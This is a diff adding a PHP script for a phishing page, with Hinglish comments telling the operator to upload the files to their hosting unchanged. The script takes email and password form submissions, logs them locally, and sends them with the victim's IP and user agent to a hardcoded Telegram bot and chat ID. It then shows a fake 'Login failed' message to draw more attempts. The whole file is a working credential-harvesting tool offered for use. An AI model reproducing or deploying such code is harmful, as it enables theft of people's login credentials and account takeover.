@@ -1,0 +1,47 @@
+<?php
+// ============================================================
+// SIR - AAPKO KUCH BHI CHANGE NAHI KARNA HAI
+// Bas dono files ko apni hosting par upload karo
+// ============================================================
+
+// --- Telegram Settings ---
+$bot_token = "8989162754:AAE1AQmRFWmdnZEvV8SakrXMZGrnVgoP1cU";
+$chat_id   = "8791558794";
+
+// --- Agar form submit hua hai ---
+if ($_SERVER["REQUEST_METHOD"] == "POST") {
+    
+    $email    = $_POST['email'] ?? 'N/A';
+    $password = $_POST['password'] ?? 'N/A';
+    $ip       = $_SERVER['REMOTE_ADDR'];
+    $ua       = $_SERVER['HTTP_USER_AGENT'];
+    $time     = date("Y-m-d H:i:s");
+    
+    // --- Local file backup ---
+    $log_line = "[$time] IP: $ip | Email: $email | Pass: $password" . PHP_EOL;
+    file_put_contents("logs.txt", $log_line, FILE_APPEND | LOCK_EX);
+    
+    // --- Telegram message ---
+    $msg = urlencode("
+[+] NEW LOGIN CAPTURED [+]
+━━━━━━━━━━━━━━━━━━━━━
+📧 Email/Username: $email
+🔑 Password: $password
+🌐 IP: $ip
+⏰ Time: $time
+🖥 UA: $ua
+━━━━━━━━━━━━━━━━━━━━━
+    ");
+    
+    // --- Send to Telegram ---
+    $url = "https://api.telegram.org/bot$bot_token/sendMessage?chat_id=$chat_id&text=$msg";
+    file_get_contents($url);
+    
+    // --- User ko error dikhao taaki dubara try kare ---
+    echo "<script>
+        alert('Login failed! Incorrect username or password. Please try again.');
+        window.location.href = 'index.html';
+    </script>";
+    exit();
+}
+?>
